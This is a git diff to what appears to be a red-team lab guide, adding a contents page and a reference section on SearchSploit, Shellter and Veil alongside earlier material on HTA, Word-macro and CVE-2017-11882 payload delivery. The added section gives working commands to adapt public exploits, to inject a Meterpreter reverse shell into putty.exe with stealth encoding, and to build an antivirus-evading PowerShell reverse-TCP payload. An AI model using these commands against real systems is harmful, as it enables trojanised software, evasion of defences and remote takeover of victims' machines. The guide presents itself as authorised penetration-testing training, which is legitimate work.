@@ -1,3 +1,24 @@
+# Offensive Security Reference Guide: Payload Generation, Delivery & Tools
+
+> **Purpose:** Generate payloads, deliver them via HTA or Word macros, and establish a reverse shell in an authorized lab environment. Alongside a practical reference guide for three common offensive security tools used in penetration testing and red team engagements.
+
+---
+
+## Table of Contents
+
+1. [Payload Generation & HTA Delivery — Lab Guide](#payload-generation--hta-delivery--lab-guide)
+   - [Part 1 — HTA Payload Delivery](#part-1--hta-payload-delivery)
+   - [Part 2 — Payload Splitting & Word Macro Execution](#part-2--payload-splitting--word-macro-execution)
+   - [Part 3 — RTF Payload & Word Embedding (CVE-2017-11882)](#part-3--rtf-payload--word-embedding-cve-2017-11882)
+   - [Key Takeaways](#key-takeaways)
+2. [Offensive Security Tools: SearchSploit, Shellter & Veil](#offensive-security-tools-searchsploit-shellter--veil)
+   - [SearchSploit](#searchsploit)
+   - [Shellter](#shellter)
+   - [Veil](#veil)
+   - [Disclaimer](#disclaimer)
+
+---
+
 # Payload Generation & HTA Delivery — Lab Guide
 
 > **Purpose:** Generate payloads, deliver them via HTA or Word macros, and establish a reverse shell in an authorized lab environment.
@@ -142,3 +163,112 @@ run
 - VBA macros need user-enabled macros; Protected View and Group Policy can block them.
 - CVE-2017-11882 needs no macros — it exploits the Equation Editor via embedded RTF.
 - All techniques require the victim to interact with the file.
+
+---
+
+# Offensive Security Tools: SearchSploit, Shellter & Veil
+
+> A practical reference guide for three common offensive security tools used in penetration testing and red team engagements.
+
+---
+
+## SearchSploit
+
+### What is SearchSploit?
+
+**SearchSploit** is the offline CLI for **Exploit-DB**. It searches a local database of public exploits, shellcodes, and PoCs based on software name, version, or CVE.
+
+### Common Options
+
+| Option | Description |
+|--------|-------------|
+| `-u` | Update local database |
+| `-m` | Copy exploit locally |
+| `-x` | View exploit |
+| `-p` | Show exploit path |
+| `-t` | Search titles only |
+| `-e` | Exact match |
+| `--cve` | Search by CVE ID |
+| `--nmap` | Parse Nmap XML |
+
+### Example
+
+```bash
+# Search for RCE exploit
+searchsploit apache rce
+
+# Copy exploit locally
+searchsploit -m <EDB-ID>
+
+# Edit exploit to match target
+nano <exploit_file>
+
+# Modify:
+# - Target IP
+# - Port
+# - URL/Parameters
+# - Credentials (if needed)
+
+# Run exploit
+python3 <exploit_file>
+```
+
+---
+
+## Shellter
+
+### What it does
+
+**Shellter** puts harmful code (shellcode) inside a normal Windows program. The program still works, but it also runs the hidden code. It is used to test if antivirus can be fooled.
+
+### Key Commands
+
+| Command | What it does |
+|---------|--------------|
+| `shellter` | Starts the tool |
+| `-f <file>` | Chooses the normal program to modify |
+| `-p <payload>` | Chooses the harmful code to inject |
+| `--lhost / --port` | Sets the address to connect back to |
+| `--stealth` | Turns on hiding mode |
+| `--encode` | Encodes the code to hide it |
+
+### Example
+
+```bash
+shellter -f putty.exe -p meterpreter_reverse_tcp --lhost 192.168.1.100 --port 4444 --stealth --encode
+```
+
+This command modifies `putty.exe`. When someone runs it, the program works normally but also connects back to the address you set.
+
+---
+
+## Veil
+
+### What it does
+
+**Veil** creates harmful files in many languages (PowerShell, Python, C#, Go, etc.). It uses encoding and tricks to help the file avoid antivirus detection.
+
+### Key Commands
+
+| Command | What it does |
+|---------|--------------|
+| `veil` | Starts the interactive menu |
+| `-t Evasion` | Chooses the payload tool |
+| `--list-payloads` | Shows all available payloads |
+| `-p <payload>` | Chooses a specific payload |
+| `--ip / --port` | Sets the address to connect back to |
+| `-o <name>` | Names the output file |
+
+### Example
+
+```bash
+veil -t Evasion -p powershell/meterpreter/rev_tcp --ip 10.0.0.1 --port 4444 -o my_payload
+```
+
+This creates a PowerShell payload that connects back to `10.0.0.1` on port `4444`. The file is saved in `/var/lib/veil/output/`.
+
+---
+
+## Disclaimer
+
+These tools are provided for **authorized security testing and educational purposes only**. Usage against systems without explicit permission is illegal. The authors assume no liability for misuse.
